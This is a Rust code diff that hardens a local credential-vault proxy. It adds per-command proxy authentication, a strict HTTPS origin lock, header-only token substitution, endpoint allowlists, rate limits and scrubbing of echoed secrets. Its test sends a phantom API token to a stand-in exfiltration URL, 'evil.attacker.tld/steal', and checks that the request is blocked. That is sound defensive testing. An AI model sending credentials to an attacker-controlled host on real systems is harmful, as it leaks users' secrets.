@@ -24,9 +24,10 @@ use std::path::Path;
 use std::sync::{Arc, Mutex};
 use std::time::Duration;
 
-use ac_ported_kirocrew::bot_surpass::{scrub_secret_from_text, verify_mediated_request_origin};
+use ac_ported_kirocrew::bot_surpass::scrub_secret_from_text;
 use base64::Engine as _;
 use chrono::Utc;
+use globset::Glob;
 use serde::{Deserialize, Serialize};
 use serde_json::json;
 use sha2::{Digest, Sha256};
@@ -607,6 +608,163 @@ pub fn generate_phantom_token(var_name: &str) -> String {
     format!("AC_PHANTOM_{rand_hex}_{safe_var}")
 }
 
+/// WS4.4: Strict WHATWG URL origin lock (RT-11a..h).
+/// - Requires `https` scheme ONLY (rejects HTTP downgrade `RT-11e`, `file://`, etc.)
+/// - Rejects any URL containing `userinfo` (`username` or `password`, `RT-11b`)
+/// - Normalizes IDN/punycode + ASCII lowercase + strips trailing dot (`RT-11c`, rejects `RT-11a`/`RT-11g`)
+/// - Requires exact port match (`port_or_known_default()`, rejects `RT-11d`)
+pub fn verify_origin_strict_v21(allowed_origin: &str, target_url: &str) -> Result<reqwest::Url, String> {
+    let allowed_raw = allowed_origin.trim();
+    let target_raw = target_url.trim();
+    if allowed_raw.is_empty() {
+        return Err("Allowed origin is empty".into());
+    }
+    let allowed = reqwest::Url::parse(allowed_raw)
+        .map_err(|e| format!("Invalid allowed_origin '{allowed_raw}': {e}"))?;
+    let target = reqwest::Url::parse(target_raw)
+        .map_err(|e| format!("Invalid target URL '{target_raw}': {e}"))?;
+
+    if !allowed.scheme().eq_ignore_ascii_case("https") {
+        return Err(format!(
+            "Allowed origin must use https:// (got '{}')",
+            allowed.scheme()
+        ));
+    }
+    if !target.scheme().eq_ignore_ascii_case("https") {
+        return Err(format!(
+            "Refused non-HTTPS scheme '{}' (HTTP downgrade blocked)",
+            target.scheme()
+        ));
+    }
+    if !target.username().is_empty() || target.password().is_some() {
+        return Err("Refused target URL containing userinfo credentials".into());
+    }
+    if !allowed.username().is_empty() || allowed.password().is_some() {
+        return Err("Allowed origin must not contain userinfo".into());
+    }
+
+    let allowed_host = allowed
+        .host_str()
+        .ok_or_else(|| "Allowed origin missing host".to_string())?
+        .to_ascii_lowercase();
+    let target_host = target
+        .host_str()
+        .ok_or_else(|| "Target URL missing host".to_string())?
+        .to_ascii_lowercase();
+
+    let norm_allowed = allowed_host.trim_end_matches('.');
+    let norm_target = target_host.trim_end_matches('.');
+    if norm_allowed.is_empty() || norm_target.is_empty() || norm_allowed != norm_target {
+        return Err(format!(
+            "Origin host mismatch: target '{norm_target}' != allowed '{norm_allowed}'"
+        ));
+    }
+
+    let allowed_port = allowed.port_or_known_default().unwrap_or(443);
+    let target_port = target.port_or_known_default().unwrap_or(443);
+    if allowed_port != target_port {
+        return Err(format!(
+            "Origin port mismatch: target :{target_port} != allowed :{allowed_port}"
+        ));
+    }
+
+    Ok(target)
+}
+
+/// WS4: Builds upstream HTTPS client with strict TLS validation and `redirect::Policy::none()`.
+/// In debug/test builds ONLY, trusts `$V21_MOCK_CA_PEM` if set so local mock upstream (`:8444`)
+/// passes TLS while untrusted self-signed servers (`:8443`, `RT-11h`) still FAIL closed!
+pub fn build_vault_upstream_client(timeout_secs: u64) -> Result<reqwest::Client, String> {
+    let mut builder = reqwest::Client::builder()
+        .connect_timeout(Duration::from_secs(6))
+        .timeout(Duration::from_secs(timeout_secs))
+        .redirect(reqwest::redirect::Policy::none())
+        .use_rustls_tls();
+
+    #[cfg(any(test, debug_assertions))]
+    {
+        if let Ok(ca_path) = std::env::var("V21_MOCK_CA_PEM") {
+            let trimmed = ca_path.trim();
+            if !trimmed.is_empty() {
+                if let Ok(pem_bytes) = std::fs::read(trimmed) {
+                    if let Ok(cert) = reqwest::Certificate::from_pem(&pem_bytes) {
+                        builder = builder.add_root_certificate(cert);
+                    }
+                }
+            }
+        }
+    }
+
+    builder.build().map_err(|e| format!("build upstream client: {e}"))
+}
+
+/// WS4.6: Upstream reflection reverse-scrubber (RT-12).
+/// Scrubs raw secrets, multi-encoding variants, AND OpenAI-style partial/masked echoes
+/// (e.g. `sk-ztc-rt1***cdef` or any 8+ char prefix/suffix slice) so an echoing upstream
+/// can never act as an oracle to leak secret bits back to the shell or LLM!
+pub fn scrub_upstream_reflection(
+    text: &str,
+    real_secrets: &[String],
+    strict_multi_encoding: bool,
+) -> (String, bool, bool, Vec<String>) {
+    let mut cleaned = text.to_string();
+    let mut any_redacted = false;
+    let mut techniques: Vec<String> = Vec::new();
+
+    // 1. Exact raw secret redaction first
+    for raw in real_secrets {
+        let sec = raw.trim();
+        if sec.len() >= 4 && cleaned.contains(sec) {
+            cleaned = cleaned.replace(sec, "[REDACTED_VAULT_SECRET]");
+            any_redacted = true;
+            push_technique(&mut techniques, "upstream_raw_echo");
+        }
+    }
+
+    // 2. Partial / masked echo redaction (OpenAI style `<first6..12>***<last4>` AND 8-char prefix/suffix!)
+    for raw in real_secrets {
+        let sec = raw.trim();
+        let chars: Vec<char> = sec.chars().collect();
+        if chars.len() < 10 {
+            continue;
+        }
+        // Scrub masked forms like `<prefix><***|...|•••><suffix>`
+        let suffix4: String = chars[chars.len().saturating_sub(4)..].iter().collect();
+        for plen in (6..=12.min(chars.len() - 4)).rev() {
+            let prefix: String = chars[..plen].iter().collect();
+            for mask in ["***", "****", "...", "•••", "…", "xxx", "XXX", "---"] {
+                let pat = format!("{prefix}{mask}{suffix4}");
+                if cleaned.contains(&pat) {
+                    cleaned = cleaned.replace(&pat, "[REDACTED_PARTIAL_SECRET]");
+                    any_redacted = true;
+                    push_technique(&mut techniques, "upstream_masked_echo");
+                }
+            }
+        }
+        // Scrub any standalone 8-char prefix or suffix (prevents 8+ char oracle substring leaks!)
+        let p8: String = chars.iter().take(8).collect();
+        let s8: String = chars[chars.len().saturating_sub(8)..].iter().collect();
+        for slice in [&p8, &s8] {
+            if cleaned.contains(slice.as_str()) {
+                cleaned = cleaned.replace(slice.as_str(), "[REDACTED_SECRET_SLICE]");
+                any_redacted = true;
+                push_technique(&mut techniques, "upstream_slice_echo");
+            }
+        }
+    }
+
+    // 3. Full multi-encoding scan on remaining body
+    let scanned = scan_and_scrub_vault_secrets(&cleaned, real_secrets, strict_multi_encoding);
+    if scanned.raw_redacted_count > 0 {
+        any_redacted = true;
+    }
+    for t in &scanned.matched_techniques {
+        push_technique(&mut techniques, t);
+    }
+
+    (scanned.cleaned_text, any_redacted, scanned.hard_blocked, techniques)
+}
+
 #[derive(Debug, Clone)]
 pub struct PhantomBinding {
     pub phantom_token: String,
@@ -615,6 +773,104 @@ pub struct PhantomBinding {
     pub vault_id: String,
     pub vault_label: String,
     pub allowed_origin: String,
+    /// Configured header name where phantom token swap is permitted (default `"authorization"`).
+    /// Any phantom token placed in URL, query, body, or other headers is blocked (`phantom_misplaced`, RT-11i).
+    pub placement_header: String,
+    pub command_id: String,
+    /// Optional explicit method allowlist (default: `GET`, `HEAD`, `POST` — blocks `DELETE` unless configured).
+    pub allowed_methods: Vec<String>,
+    /// Optional explicit path glob allowlist (e.g. `["/v1/models", "/v1/chat/completions"]`).
+    pub allowed_paths: Vec<String>,
+    /// Per-command request rate cap (default: 20).
+    pub max_requests: u32,
+}
+
+impl PhantomBinding {
+    pub fn with_defaults(
+        phantom_token: String,
+        real_secret: Zeroizing<String>,
+        var_name: String,
+        vault_id: String,
+        vault_label: String,
+        allowed_origin: String,
+    ) -> Self {
+        Self {
+            phantom_token,
+            real_secret,
+            var_name,
+            vault_id,
+            vault_label,
+            allowed_origin,
+            placement_header: "authorization".to_string(),
+            command_id: format!("cmd_{}", Uuid::new_v4().simple()),
+            allowed_methods: Vec::new(),
+            allowed_paths: Vec::new(),
+            max_requests: 20,
+        }
+    }
+}
+
+/// WS4.7: Enforces per-item allowed HTTP methods and path globs (RT-15).
+pub fn check_endpoint_policy(binding: &PhantomBinding, method: &str, path: &str) -> Result<(), String> {
+    let method_up = method.to_ascii_uppercase();
+    let clean_path = path.split('?').next().unwrap_or("/");
+
+    if !binding.allowed_methods.is_empty() {
+        if !binding
+            .allowed_methods
+            .iter()
+            .any(|m| m.eq_ignore_ascii_case(&method_up))
+        {
+            return Err(format!(
+                "Endpoint policy blocked method {method_up} on '{clean_path}' (allowed: {:?})",
+                binding.allowed_methods
+            ));
+        }
+    } else if !matches!(method_up.as_str(), "GET" | "HEAD" | "POST") {
+        return Err(format!(
+            "Default endpoint policy blocked destructive/mutating method {method_up} on '{clean_path}'"
+        ));
+    }
+
+    if !binding.allowed_paths.is_empty() {
+        let mut matched = false;
+        for pat in &binding.allowed_paths {
+            if let Ok(g) = Glob::new(pat) {
+                if g.compile_matcher().is_match(clean_path) {
+                    matched = true;
+                    break;
+                }
+            } else if clean_path == pat {
+                matched = true;
+                break;
+            }
+        }
+        if !matched {
+            return Err(format!(
+                "Endpoint policy blocked path '{clean_path}' (not in allowed_paths {:?})",
+                binding.allowed_paths
+            ));
+        }
+    } else {
+        // Default high-risk destructive/costly endpoint blocklist unless explicitly allowed on item
+        let blocked_defaults = [
+            "/v1/files/*",
+            "/v1/fine_tuning/*",
+            "/v1/organization/*",
+            "/v1/billing/*",
+        ];
+        for pat in blocked_defaults {
+            if let Ok(g) = Glob::new(pat) {
+                if g.compile_matcher().is_match(clean_path) {
+                    return Err(format!(
+                        "Default endpoint policy blocked high-risk endpoint {method_up} '{clean_path}'"
+                    ));
+                }
+            }
+        }
+    }
+
+    Ok(())
 }
 
 #[derive(Debug, Clone)]
@@ -628,6 +884,8 @@ pub struct ProxyAuditEvent {
 
 pub struct EphemeralPhantomProxy {
     pub port: u16,
+    pub command_id: String,
+    proxy_auth_token: String,
     cancel: CancellationToken,
     events: Arc<Mutex<Vec<ProxyAuditEvent>>>,
 }
@@ -635,6 +893,15 @@ pub struct EphemeralPhantomProxy {
 impl EphemeralPhantomProxy {
     pub fn proxy_base_url(&self) -> String {
         format!("http://127.0.0.1:{}", self.port)
+    }
+
+    pub fn proxy_auth_token(&self) -> &str {
+        &self.proxy_auth_token
+    }
+
+    /// Authenticated reverse-proxy base URL (`http://127.0.0.1:<port>/p/<auth_token>`, Decision D1 & RT-14).
+    pub fn authenticated_base_url(&self) -> String {
+        format!("http://127.0.0.1:{}/p/{}", self.port, self.proxy_auth_token)
     }
 
     pub fn take_events(&self) -> Vec<ProxyAuditEvent> {
@@ -656,7 +923,8 @@ impl Drop for EphemeralPhantomProxy {
 }
 
 /// Starts a short-lived local mediated HTTP proxy bound strictly to `127.0.0.1:0`
-/// for the lifetime of a single `bot_run_terminal` invocation.
+/// for the lifetime of a single `bot_run_terminal` invocation, guarded by a per-command
+/// random 128-bit `proxy_auth_token` (RT-14).
 pub async fn start_ephemeral_phantom_proxy(
     bindings: Vec<PhantomBinding>,
     is_tainted: bool,
@@ -671,11 +939,21 @@ pub async fn start_ephemeral_phantom_proxy(
         .map_err(|e| format!("phantom proxy addr: {e}"))?
         .port();
 
+    let command_id = bindings
+        .first()
+        .map(|b| b.command_id.clone())
+        .filter(|s| !s.is_empty())
+        .unwrap_or_else(|| format!("cmd_{}", Uuid::new_v4().simple()));
+    let proxy_auth_token = Uuid::new_v4().simple().to_string();
+    let auth_child = Arc::new(proxy_auth_token.clone());
+
     let cancel = CancellationToken::new();
     let cancel_child = cancel.clone();
     let bindings_arc = Arc::new(bindings);
     let events: Arc<Mutex<Vec<ProxyAuditEvent>>> = Arc::new(Mutex::new(Vec::new()));
     let events_child = Arc::clone(&events);
+    let req_counts: Arc<Mutex<HashMap<String, u32>>> = Arc::new(Mutex::new(HashMap::new()));
+    let req_counts_child = Arc::clone(&req_counts);
 
     tokio::spawn(async move {
         loop {
@@ -685,11 +963,15 @@ pub async fn start_ephemeral_phantom_proxy(
                     let Ok((stream, _peer)) = accepted else { break; };
                     let b = Arc::clone(&bindings_arc);
                     let ev = Arc::clone(&events_child);
+                    let auth = Arc::clone(&auth_child);
+                    let counts = Arc::clone(&req_counts_child);
                     tokio::spawn(async move {
                         handle_phantom_proxy_connection(
                             stream,
                             b,
                             ev,
+                            auth,
+                            counts,
                             is_tainted,
                             taint_guard_enabled,
                             strict_multi_encoding,
@@ -702,6 +984,8 @@ pub async fn start_ephemeral_phantom_proxy(
 
     Ok(EphemeralPhantomProxy {
         port,
+        command_id,
+        proxy_auth_token,
         cancel,
         events,
     })
@@ -767,6 +1051,8 @@ async fn handle_phantom_proxy_connection(
     mut stream: tokio::net::TcpStream,
     bindings: Arc<Vec<PhantomBinding>>,
     events: Arc<Mutex<Vec<ProxyAuditEvent>>>,
+    proxy_auth_token: Arc<String>,
+    req_counts: Arc<Mutex<HashMap<String, u32>>>,
     is_tainted: bool,
     taint_guard_enabled: bool,
     strict_multi_encoding: bool,
@@ -825,15 +1111,15 @@ async fn handle_phantom_proxy_connection(
     };
     let mut parts = req_line.split_whitespace();
     let method = parts.next().unwrap_or("GET").to_ascii_uppercase();
-    let req_target = parts.next().unwrap_or("/");
+    let raw_req_target = parts.next().unwrap_or("/");
 
     if method == "CONNECT" {
-        // Reject raw TLS tunnel so clients cannot smuggle phantom tokens past origin inspection
+        // WS4 (RT-11f): Reject raw TLS CONNECT tunnel so clients cannot smuggle phantom tokens past origin inspection
         write_http_json(
             &mut stream,
             403,
             "Forbidden",
-            r#"{"error":"Use http://127.0.0.1:<port>/vault-proxy?target=https://... so AndroidCode can enforce Vault origin lock and response redaction."}"#,
+            r#"{"error":"CONNECT tunneling is disabled. Use authenticated /p/<token>/vault-proxy?target=https://... or base-URL reverse proxy mode."}"#,
         )
         .await;
         return;
@@ -849,11 +1135,67 @@ async fn handle_phantom_proxy_connection(
             headers_lc.insert(kl.clone(), val.clone());
             if !matches!(
                 kl.as_str(),
-                "host" | "connection" | "proxy-connection" | "content-length" | "x-vault-target" | "accept-encoding"
+                "host"
+                    | "connection"
+                    | "proxy-connection"
+                    | "proxy-authorization"
+                    | "x-vault-proxy-auth"
+                    | "content-length"
+                    | "x-vault-target"
+                    | "accept-encoding"
             ) {
                 forward_headers.push((key, val));
             }
         }
+    }
+
+    // WS4.2 (RT-14): Verify per-command random proxy authentication credential!
+    // Accepted via `X-Vault-Proxy-Auth`, `Proxy-Authorization: Bearer <token>`, OR `/p/<token>/...` path prefix.
+    let mut req_target_stripped = raw_req_target.to_string();
+    let mut path_auth_ok = false;
+    if let Some(after_p) = raw_req_target.strip_prefix("/p/") {
+        if let Some((cand_tok, rest)) = after_p.split_once('/') {
+            if constant_time_eq(cand_tok.as_bytes(), proxy_auth_token.as_bytes()) {
+                path_auth_ok = true;
+                req_target_stripped = format!("/{rest}");
+            }
+        }
+    }
+    let header_auth_ok = headers_lc
+        .get("x-vault-proxy-auth")
+        .map(|v| constant_time_eq(v.trim().as_bytes(), proxy_auth_token.as_bytes()))
+        .unwrap_or(false)
+        || headers_lc
+            .get("proxy-authorization")
+            .map(|v| {
+                let raw = v.trim();
+                let tok = raw
+                    .strip_prefix("Bearer ")
+                    .or_else(|| raw.strip_prefix("bearer "))
+                    .unwrap_or(raw)
+                    .trim();
+                constant_time_eq(tok.as_bytes(), proxy_auth_token.as_bytes())
+            })
+            .unwrap_or(false);
+
+    if !path_auth_ok && !header_auth_ok {
+        if let Ok(mut evs) = events.lock() {
+            evs.push(ProxyAuditEvent {
+                action: "proxy_auth_rejected".into(),
+                vault_id: String::new(),
+                vault_label: "Vault Proxy".into(),
+                outcome: "blocked".into(),
+                detail: format!("Rejected unauthenticated localhost proxy attempt ({method} {raw_req_target})"),
+            });
+        }
+        write_http_json(
+            &mut stream,
+            407,
+            "Proxy Authentication Required",
+            r#"{"error":"Per-command Vault Proxy authentication credential is required (RT-14)."}"#,
+        )
+        .await;
+        return;
     }
 
     let body_bytes = if buf.len() > he {
@@ -861,28 +1203,69 @@ async fn handle_phantom_proxy_connection(
     } else {
         &[]
     };
-    let mut body_text = String::from_utf8_lossy(body_bytes).to_string();
+    let body_text = String::from_utf8_lossy(body_bytes).to_string();
 
-    let Some(mut target_url) = extract_target_url(req_target, &headers_lc) else {
+    // Determine which phantom tokens appear ANYWHERE in request first
+    let mut matched_bindings: Vec<&PhantomBinding> = Vec::new();
+    let mut misplaced_binding: Option<(&PhantomBinding, &'static str)> = None;
+    for b in bindings.iter() {
+        let allowed_hdr = if b.placement_header.trim().is_empty() {
+            "authorization"
+        } else {
+            b.placement_header.trim()
+        };
+        let in_raw_target = req_target_stripped.contains(&b.phantom_token)
+            || headers_lc
+                .get("x-vault-target")
+                .map(|v| v.contains(&b.phantom_token))
+                .unwrap_or(false);
+        let in_body = body_text.contains(&b.phantom_token);
+        let in_wrong_hdr = forward_headers
+            .iter()
+            .any(|(k, v)| v.contains(&b.phantom_token) && !k.eq_ignore_ascii_case(allowed_hdr));
+        let in_auth_hdr = forward_headers
+            .iter()
+            .any(|(k, v)| v.contains(&b.phantom_token) && k.eq_ignore_ascii_case(allowed_hdr));
+
+        if in_raw_target {
+            misplaced_binding = Some((b, "url/query"));
+        } else if in_body {
+            misplaced_binding = Some((b, "request_body"));
+        } else if in_wrong_hdr {
+            misplaced_binding = Some((b, "non_auth_header"));
+        }
+
+        if in_auth_hdr || in_raw_target || in_body || in_wrong_hdr {
+            matched_bindings.push(b);
+        }
+    }
+
+    // WS4.5 (RT-11i): Swap ONLY in the configured auth header! Refuse misplaced phantom tokens!
+    if let Some((b, location)) = misplaced_binding {
+        if let Ok(mut evs) = events.lock() {
+            evs.push(ProxyAuditEvent {
+                action: "phantom_misplaced".into(),
+                vault_id: b.vault_id.clone(),
+                vault_label: b.vault_label.clone(),
+                outcome: "blocked".into(),
+                detail: format!(
+                    "Blocked misplaced phantom token ${} in {location} (only allowed in '{}' header)",
+                    b.var_name, b.placement_header
+                ),
+            });
+        }
         write_http_json(
             &mut stream,
-            400,
-            "Bad Request",
-            r#"{"error":"Missing target URL. Use /vault-proxy?target=https://... or X-Vault-Target header."}"#,
+            403,
+            "Forbidden",
+            &json!({
+                "error": format!("Phantom token may only be placed in configured '{}' header, not in {location}.", b.placement_header),
+                "code": "phantom_misplaced"
+            })
+            .to_string(),
         )
         .await;
         return;
-    };
-
-    // Determine which phantom tokens appear anywhere in headers, target URL, or body
-    let mut matched_bindings: Vec<&PhantomBinding> = Vec::new();
-    for b in bindings.iter() {
-        let in_url = target_url.contains(&b.phantom_token);
-        let in_body = body_text.contains(&b.phantom_token);
-        let in_hdr = forward_headers.iter().any(|(_, v)| v.contains(&b.phantom_token));
-        if in_url || in_body || in_hdr {
-            matched_bindings.push(b);
-        }
     }
 
     if matched_bindings.is_empty() {
@@ -890,11 +1273,68 @@ async fn handle_phantom_proxy_connection(
             &mut stream,
             403,
             "Forbidden",
-            r#"{"error":"AndroidCode Vault Proxy only forwards requests authenticated with an active Vault Phantom Token."}"#,
+            r#"{"error":"AndroidCode Vault Proxy only forwards requests authenticated with an active single-command Vault Phantom Token."}"#,
         )
         .await;
         return;
     }
+
+    // Extract target URL: explicit `X-Vault-Target` / `?target=` OR reverse-proxy base-URL mode (Decision D1)!
+    let target_url = if let Some(explicit) = extract_target_url(&req_target_stripped, &headers_lc) {
+        explicit
+    } else if req_target_stripped.starts_with('/') && !req_target_stripped.starts_with("/vault-proxy") {
+        let base = matched_bindings[0].allowed_origin.trim().trim_end_matches('/');
+        if base.is_empty() {
+            write_http_json(&mut stream, 400, "Bad Request", r#"{"error":"Missing allowed_origin for base-URL reverse proxy mode."}"#).await;
+            return;
+        }
+        format!("{base}{req_target_stripped}")
+    } else {
+        write_http_json(
+            &mut stream,
+            400,
+            "Bad Request",
+            r#"{"error":"Missing target URL. Use /p/<auth>/vault-proxy?target=https://..., /p/<auth>/v1/..., or X-Vault-Target."}"#,
+        )
+        .await;
+        return;
+    };
+
+    // WS4.4 (RT-10, RT-11a..g): Strict WHATWG URL origin lock for EVERY matched binding!
+    let mut parsed_target: Option<reqwest::Url> = None;
+    for b in &matched_bindings {
+        match verify_origin_strict_v21(&b.allowed_origin, &target_url) {
+            Ok(u) => {
+                parsed_target = Some(u);
+            }
+            Err(origin_err) => {
+                if let Ok(mut evs) = events.lock() {
+                    evs.push(ProxyAuditEvent {
+                        action: "proxy_origin_blocked".into(),
+                        vault_id: b.vault_id.clone(),
+                        vault_label: b.vault_label.clone(),
+                        outcome: "blocked".into(),
+                        detail: format!(
+                            "Blocked {method} {target_url} for ${}: {origin_err}",
+                            b.var_name
+                        ),
+                    });
+                }
+                let err_body = json!({
+                    "error": format!(
+                        "Vault Origin Lock blocked request to '{}': {}",
+                        target_url, origin_err
+                    ),
+                    "originLocked": true
+                })
+                .to_string();
+                write_http_json(&mut stream, 403, "Forbidden", &err_body).await;
+                return;
+            }
+        }
+    }
+    let target_parsed = parsed_target.expect("at least one matched binding verified");
+    let target_path = target_parsed.path().to_string();
 
     // Taint Guard: block non-GET mutations carrying Vault tokens on tainted turns!
     if is_tainted && taint_guard_enabled && method != "GET" && method != "HEAD" {
@@ -905,7 +1345,7 @@ async fn handle_phantom_proxy_connection(
                     vault_id: b.vault_id.clone(),
                     vault_label: b.vault_label.clone(),
                     outcome: "blocked".into(),
-                    detail: format!("Blocked tainted {method} request via Vault Proxy to {target_url}"),
+                    detail: format!("Blocked tainted {method} {target_path} via Vault Proxy to {}", b.allowed_origin),
                 });
             }
         }
@@ -919,67 +1359,91 @@ async fn handle_phantom_proxy_connection(
         return;
     }
 
-    // Strict origin lock: EVERY referenced phantom token MUST allow `target_url`!
+    // WS4.7 (RT-15): Per-item allowed methods, path globs, and per-command rate cap!
     for b in &matched_bindings {
-        if b.allowed_origin.is_empty() || verify_mediated_request_origin(&b.allowed_origin, &target_url).is_err() {
+        if let Err(ep_err) = check_endpoint_policy(b, &method, &target_path) {
             if let Ok(mut evs) = events.lock() {
                 evs.push(ProxyAuditEvent {
-                    action: "proxy_origin_blocked".into(),
+                    action: "proxy_endpoint_blocked".into(),
+                    vault_id: b.vault_id.clone(),
+                    vault_label: b.vault_label.clone(),
+                    outcome: "blocked".into(),
+                    detail: format!("Blocked {method} {target_path} on {}: {ep_err}", b.allowed_origin),
+                });
+            }
+            write_http_json(
+                &mut stream,
+                403,
+                "Forbidden",
+                &json!({"error": ep_err, "code": "proxy_endpoint_blocked"}).to_string(),
+            )
+            .await;
+            return;
+        }
+        let max_reqs = if b.max_requests == 0 { 20 } else { b.max_requests };
+        let rate_exceeded = {
+            if let Ok(mut counts) = req_counts.lock() {
+                let c = counts.entry(b.vault_id.clone()).or_insert(0);
+                if *c >= max_reqs {
+                    true
+                } else {
+                    *c += 1;
+                    false
+                }
+            } else {
+                false
+            }
+        };
+        if rate_exceeded {
+            if let Ok(mut evs) = events.lock() {
+                evs.push(ProxyAuditEvent {
+                    action: "proxy_rate_limited".into(),
                     vault_id: b.vault_id.clone(),
                     vault_label: b.vault_label.clone(),
                     outcome: "blocked".into(),
                     detail: format!(
-                        "Blocked phantom token ${} for unauthorized destination '{}' (allowed: '{}')",
-                        b.var_name,
-                        target_url,
-                        if b.allowed_origin.is_empty() { "<none>" } else { &b.allowed_origin }
+                        "Rate cap exceeded ({max_reqs} req/cmd) for {method} {target_path} on {}",
+                        b.allowed_origin
                     ),
                 });
             }
-            let err_body = json!({
-                "error": format!(
-                    "Vault Origin Lock blocked request to '{}'. Secret '{}' is only authorized for '{}'.",
-                    target_url,
-                    b.var_name,
-                    if b.allowed_origin.is_empty() { "(no HTTPS origin configured)" } else { &b.allowed_origin }
-                ),
-                "originLocked": true
-            })
-            .to_string();
-            write_http_json(&mut stream, 403, "Forbidden", &err_body).await;
+            write_http_json(
+                &mut stream,
+                429,
+                "Too Many Requests",
+                &json!({"error": format!("Vault Proxy rate limit exceeded ({max_reqs} requests/command)"), "code": "proxy_rate_limited"}).to_string(),
+            )
+            .await;
             return;
         }
     }
 
-    // Substitute phantom tokens -> real secrets strictly in memory inside Rust
+    // Substitute phantom tokens -> real secrets STRICTLY inside the configured auth header only!
     let mut real_secrets: Vec<String> = Vec::with_capacity(matched_bindings.len());
     for b in &matched_bindings {
-        target_url = target_url.replace(&b.phantom_token, &b.real_secret);
-        body_text = body_text.replace(&b.phantom_token, &b.real_secret);
-        for (_, v) in &mut forward_headers {
-            if v.contains(&b.phantom_token) {
+        let allowed_hdr = if b.placement_header.trim().is_empty() {
+            "authorization"
+        } else {
+            b.placement_header.trim()
+        };
+        for (k, v) in &mut forward_headers {
+            if k.eq_ignore_ascii_case(allowed_hdr) && v.contains(&b.phantom_token) {
                 *v = v.replace(&b.phantom_token, &b.real_secret);
             }
         }
         real_secrets.push(b.real_secret.as_str().to_string());
     }
 
-    let client = match reqwest::Client::builder()
-        .connect_timeout(Duration::from_secs(6))
-        .timeout(Duration::from_secs(12))
-        .redirect(reqwest::redirect::Policy::none())
-        .use_rustls_tls()
-        .build()
-    {
+    let client = match build_vault_upstream_client(12) {
         Ok(c) => c,
         Err(e) => {
-            write_http_json(&mut stream, 502, "Bad Gateway", &json!({"error": e.to_string()}).to_string()).await;
+            write_http_json(&mut stream, 502, "Bad Gateway", &json!({"error": e}).to_string()).await;
             return;
         }
     };
 
     let req_method = reqwest::Method::from_bytes(method.as_bytes()).unwrap_or(reqwest::Method::GET);
-    let mut req = client.request(req_method, &target_url);
+    let mut req = client.request(req_method, target_parsed.as_str());
     for (k, v) in &forward_headers {
         req = req.header(k, v);
     }
@@ -992,8 +1456,9 @@ async fn handle_phantom_proxy_connection(
             let status = resp.status().as_u16();
             let reason = resp.status().canonical_reason().unwrap_or("OK");
             let raw_resp_body = resp.text().await.unwrap_or_default();
-            let scanned = scan_and_scrub_vault_secrets(&raw_resp_body, &real_secrets, strict_multi_encoding);
-            let final_body = if scanned.hard_blocked {
+            let (scrubbed_body, any_redacted, hard_blocked, techniques) =
+                scrub_upstream_reflection(&raw_resp_body, &real_secrets, strict_multi_encoding);
+            let final_body = if hard_blocked {
                 if let Ok(mut evs) = events.lock() {
                     for b in &matched_bindings {
                         evs.push(ProxyAuditEvent {
@@ -1001,7 +1466,9 @@ async fn handle_phantom_proxy_connection(
                             vault_id: b.vault_id.clone(),
                             vault_label: b.vault_label.clone(),
                             outcome: "blocked".into(),
-                            detail: format!("Upstream response echoed encoded secret ({:?}) — blocked", scanned.matched_techniques),
+                            detail: format!(
+                                "Upstream {method} {target_path} echoed encoded secret ({techniques:?}) — blocked"
+                            ),
                         });
                     }
                 }
@@ -1013,12 +1480,15 @@ async fn handle_phantom_proxy_connection(
                             action: "proxy_forward".into(),
                             vault_id: b.vault_id.clone(),
                             vault_label: b.vault_label.clone(),
-                            outcome: if scanned.raw_redacted_count > 0 { "redacted".into() } else { "allowed".into() },
-                            detail: format!("Mediated {method} -> {} (HTTP {status})", b.allowed_origin),
+                            outcome: if any_redacted { "redacted".into() } else { "allowed".into() },
+                            detail: format!(
+                                "Mediated {method} {target_path} -> {} (HTTP {status})",
+                                b.allowed_origin
+                            ),
                         });
                     }
                 }
-                scanned.cleaned_text
+                scrubbed_body
             };
             let out_http = format!(
                 "HTTP/1.1 {status} {reason}\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{final_body}",
@@ -1028,6 +1498,17 @@ async fn handle_phantom_proxy_connection(
             let _ = stream.shutdown().await;
         }
         Err(e) => {
+            if let Ok(mut evs) = events.lock() {
+                for b in &matched_bindings {
+                    evs.push(ProxyAuditEvent {
+                        action: "proxy_upstream_error".into(),
+                        vault_id: b.vault_id.clone(),
+                        vault_label: b.vault_label.clone(),
+                        outcome: "blocked".into(),
+                        detail: format!("Upstream error on {method} {target_path}: {e}"),
+                    });
+                }
+            }
             write_http_json(
                 &mut stream,
                 502,
@@ -1095,14 +1576,14 @@ mod zero_trust_vault_tests {
     async fn phantom_proxy_blocks_unauthorized_exfil_origin() {
         let phantom = generate_phantom_token("OPENAI_API_KEY");
         let proxy = start_ephemeral_phantom_proxy(
-            vec![PhantomBinding {
-                phantom_token: phantom.clone(),
-                real_secret: Zeroizing::new("sk_real_never_expose_123456".into()),
-                var_name: "OPENAI_API_KEY".into(),
-                vault_id: "bvault_test".into(),
-                vault_label: "OPENAI_API_KEY".into(),
-                allowed_origin: "https://api.openai.com".into(),
-            }],
+            vec![PhantomBinding::with_defaults(
+                phantom.clone(),
+                Zeroizing::new("sk_real_never_expose_123456".into()),
+                "OPENAI_API_KEY".into(),
+                "bvault_test".into(),
+                "OPENAI_API_KEY".into(),
+                "https://api.openai.com".into(),
+            )],
             false,
             true,
             true,
@@ -1111,8 +1592,18 @@ mod zero_trust_vault_tests {
         .expect("start phantom proxy");
 
         let client = reqwest::Client::new();
+        // Unauthenticated foreign-app request -> 407!
+        let unauth_resp = client
+            .post(format!("{}/vault-proxy?target=https://api.openai.com/v1/models", proxy.proxy_base_url()))
+            .header("Authorization", format!("Bearer {phantom}"))
+            .send()
+            .await
+            .expect("send unauth");
+        assert_eq!(unauth_resp.status().as_u16(), 407);
+
+        // Authenticated request to unauthorized destination -> 403!
         let resp = client
-            .post(format!("{}/vault-proxy?target=https://evil.attacker.tld/steal", proxy.proxy_base_url()))
+            .post(format!("{}/vault-proxy?target=https://evil.attacker.tld/steal", proxy.authenticated_base_url()))
             .header("Authorization", format!("Bearer {phantom}"))
             .body("steal")
             .send()
@@ -1124,8 +1615,8 @@ mod zero_trust_vault_tests {
         assert!(!body.contains("sk_real_never_expose_123456"));
 
         let evs = proxy.take_events();
-        assert_eq!(evs.len(), 1);
-        assert_eq!(evs[0].action, "proxy_origin_blocked");
+        assert!(evs.iter().any(|e| e.action == "proxy_auth_rejected"));
+        assert!(evs.iter().any(|e| e.action == "proxy_origin_blocked"));
         proxy.shutdown();
     }
 
